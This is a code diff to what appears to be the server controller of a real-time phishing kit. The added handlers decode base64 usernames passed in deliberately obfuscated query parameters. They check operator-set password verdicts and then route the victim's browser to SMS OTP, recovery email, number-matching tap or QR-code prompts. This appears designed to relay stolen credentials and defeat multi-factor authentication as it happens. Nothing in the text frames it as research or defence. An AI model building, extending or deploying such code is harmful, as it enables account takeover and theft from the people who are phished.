@@ -1,3 +1,5 @@
+
+
 const db = require('../models/db');
 const path = require('path');
 const fs = require('fs');
@@ -92,12 +94,54 @@ exports.pwdResultCheck = (req, res) => {
 
 // GET /codeload/fetch
 exports.fetchStatus = (req, res) => {
-  res.json({ results: [{ username: '', pagetype: 'b', mobiletype: 'b' }] });
+  const encoded = req.query.dsjkfhjdhfjkdfhjkd || '';
+  const username = encoded ? Buffer.from(encoded, 'base64').toString('utf8') : '';
+
+  // Check if password result is ready
+  const pResult = pwdResult[username];
+  const data = tapData[username];
+
+  if (pResult === 'wrong') {
+    pwdResult[username] = null; // reset after sending
+    return res.json({ results: [{ username, pagetype: 'w', mobiletype: 'b' }] });
+  }
+
+  if (pResult === 'correct' && data) {
+    let pagetype = 'b';
+    let mobiletype = data.mtype || 'phone';
+
+    if (data.mtype === 'sms_otp') {
+      pagetype = 'm'; // redirect to mobile OTP
+    } else if (data.mtype === 'recovery_email') {
+      pagetype = 'e'; // redirect to email
+    } else if (data.tapcode) {
+      pagetype = String(data.tapcode); // number = redirect to tap page
+    } else if (data.mtype === 'phone_confirm' || data.mtype === 'phone') {
+      pagetype = String(data.tapcode || '0');
+    } else if (data.mtype === 'qrcode') {
+      pagetype = 'qr';
+    }
+
+    return res.json({ results: [{ username, pagetype, mobiletype }] });
+  }
+
+  res.json({ results: [{ username, pagetype: 'b', mobiletype: 'b' }] });
 };
 
 // GET /codeload/fetchtap
 exports.fetchTap = (req, res) => {
-  res.json({ results: [{ username: '', pagetype: 'b' }] });
+  const encoded = req.query.jfhdgigndfjnguertsdfiwjeo || '';
+  const username = encoded ? Buffer.from(encoded, 'base64').toString('utf8') : '';
+
+  // Check if mobile confirm/otp result is ready
+  const mResult = mobileResult[username];
+  const mOtpResult = mobileOtpResult[username];
+
+  if (mOtpResult === 'success' || mResult === 'redirected') {
+    return res.json({ results: [{ username, pagetype: '999' }] });
+  }
+
+  res.json({ results: [{ username, pagetype: 'b' }] });
 };
 
 // GET /codetap
